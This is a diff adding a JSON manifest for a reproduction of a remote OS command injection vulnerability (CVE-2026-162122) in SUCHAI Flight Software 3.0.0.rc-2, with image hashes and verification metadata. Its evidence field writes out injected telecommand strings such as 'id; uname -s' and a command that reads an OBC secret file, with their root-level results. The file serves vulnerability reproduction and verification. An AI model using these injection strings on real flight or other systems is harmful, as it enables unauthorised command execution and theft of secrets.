@@ -1,0 +1,38 @@
+{
+  "schema": 1,
+  "software": "SUCHAI Flight Software",
+  "version": "3.0.0.rc-2",
+  "image": {
+    "tag": "suchai-fsw:3.0.0.rc-2",
+    "digest": "sha256:2f69eb87e39a13b7994d83d6743894ebb3b1478874027032add042cea6806972",
+    "tar_sha256": "54078735687cfb7e607b45fcfe1f6c2c923f152acf574dd61b93af7889d0c19c",
+    "tar_bytes": 78027264,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 267355787,
+      "after_bytes": 74926216,
+      "methods": [
+        "multi-stage-build",
+        "drop-build-toolchain-and-suchai-source",
+        "debian-slim-final-base"
+      ],
+      "verified_digest": "sha256:2f69eb87e39a13b7994d83d6743894ebb3b1478874027032add042cea6806972"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162122",
+      "title": "CVE-2026-162122 —— SUCHAI Flight Software 3.0.0.rc-2 obc_system 远程 OS 命令注入（复现报告）",
+      "verdict": "PASS",
+      "evidence": "SUCHAI-Flight-Software 3.0.0.rc-2 src/system/cmdOBC.c obc_system() calls system(params) on the remote TC parameter string: TC 'obc_system id; uname -s' -> uid=0(root) + Linux; 'obc_system echo $(cat /etc/suchai/obc-secret.txt)' -> SUCHAI-OBC-SECRET-a1b2c3d4; 'touch /tmp/suchai_pwned' marker confirmed; unknown TC rejected (found=false, rc=-2); restricted control blocks remote obc_system (blocked=true, rc=-3, no secret)",
+      "poc": "poc/cve-2026-162122.py",
+      "verified_on": "sha256:2f69eb87e39a13b7994d83d6743894ebb3b1478874027032add042cea6806972",
+      "verified_at": "2026-12-31T02:08:01Z",
+      "nonce": "RV-5d3739ec008e79cb7fdff804",
+      "pcap": "evidence/CVE-2026-162122.pcap",
+      "pcap_sha256": "3f58ea36a12383b643bee1b2dbe63a4c3cccfdbfe8e8f480b9e6914e255eb769",
+      "pcap_packets": 84,
+      "report": "REPORT-CVE-2026-162122.md"
+    }
+  ]
+}
